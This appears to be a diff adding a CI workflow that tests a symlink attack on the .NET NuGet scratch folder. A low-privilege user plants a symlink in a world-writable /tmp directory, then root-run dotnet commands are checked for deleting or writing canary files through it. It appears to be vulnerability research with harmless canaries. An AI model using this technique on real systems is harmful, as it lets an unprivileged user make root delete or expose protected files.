@@ -1,0 +1,53 @@
+name: NuGetScratch deletion and content enumeration
+on:
+  push:
+    branches:
+      - 'apex-l26-esc*'
+
+jobs:
+  esc2:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Setup canaries and attacker dir
+        shell: bash
+        run: |
+          set -x
+          sudo -n useradd -m -s /bin/bash attacker || true
+          sudo -n mkdir -p /root/l26-canary /root/l26-canary3
+          echo CANARY-A | sudo -n tee /root/l26-canary/canary1.txt >/dev/null
+          echo CANARY-C | sudo -n tee /root/l26-canary3/canary3.txt >/dev/null
+          echo OUTSIDE | sudo -n tee /root/l26-control.txt >/dev/null
+          sudo -n rm -rf /tmp/NuGetScratchroot
+          sudo -n -u attacker sh -c 'mkdir -p /tmp/NuGetScratchroot && chmod 0777 /tmp/NuGetScratchroot && ln -s /root/l26-canary /tmp/NuGetScratchroot/sub'
+          sudo -n ls -la /tmp/NuGetScratchroot
+      - name: DeleteArm root clear with attacker subdir symlink
+        shell: bash
+        run: |
+          set +e
+          date -u
+          timeout -k 3 30 sudo -n -H sh -c 'export DOTNET_CLI_TELEMETRY_OPTOUT=1 DOTNET_NOLOGO=1; dotnet nuget locals temp --clear'
+          echo "CLEAR_RC=$?"
+          date -u
+          echo "CANARY1=$(sudo -n test -e /root/l26-canary/canary1.txt && echo yes || echo no)"
+          echo "CONTROL=$(sudo -n test -e /root/l26-control.txt && echo yes || echo no)"
+          sudo -n ls -la /root/l26-canary 2>&1
+      - name: Enumerate test/tool/publish/new-install artifacts
+        shell: bash
+        run: |
+          set +e
+          date -u
+          sudo -n -H mkdir -p /root/e2 && cd /root/e2 2>/dev/null
+          timeout -k 5 90 sudo -n -H sh -c 'export DOTNET_CLI_TELEMETRY_OPTOUT=1 DOTNET_NOLOGO=1; cd /root/e2 && dotnet new xunit -n T --force >/dev/null 2>&1; cd T && dotnet test >/tmp/root-test.log 2>&1; echo TEST_RC=$?'
+          sudo -n find /tmp/NuGetScratchroot -mindepth 1 -user root -printf '%M|%u|%g|%s|%p\n' 2>&1 | grep -v '/lock/' | head -30
+          timeout -k 5 90 sudo -n -H sh -c 'export DOTNET_CLI_TELEMETRY_OPTOUT=1 DOTNET_NOLOGO=1; dotnet tool install --tool-path /root/e2/tools dotnet-ef >/tmp/root-tool.log 2>&1; echo TOOL_RC=$?; tail -2 /tmp/root-tool.log'
+          echo '--- scratch after tool install (non-lock) ---'
+          sudo -n find /tmp/NuGetScratchroot -mindepth 1 -user root -printf '%M|%u|%g|%s|%p\n' 2>&1 | grep -v '/lock/' | head -30
+          timeout -k 5 90 sudo -n -H sh -c 'export DOTNET_CLI_TELEMETRY_OPTOUT=1 DOTNET_NOLOGO=1; cd /root/e2/T && dotnet publish -c Release -o /root/e2/pub >/tmp/root-pub.log 2>&1; echo PUB_RC=$?'
+          echo '--- scratch after publish (non-lock) ---'
+          sudo -n find /tmp/NuGetScratchroot -mindepth 1 -user root -printf '%M|%u|%g|%s|%p\n' 2>&1 | grep -v '/lock/' | head -30
+          date -u
+      - name: Attacker view after root operations
+        shell: bash
+        run: |
+          set +e
+          sudo -n -u attacker sh -c 'ls -la /tmp/NuGetScratchroot; find /tmp/NuGetScratchroot -maxdepth 3 -printf "%M|%u|%g|%s|%p\n" 2>/dev/null | grep -v /lock/ | head -30'
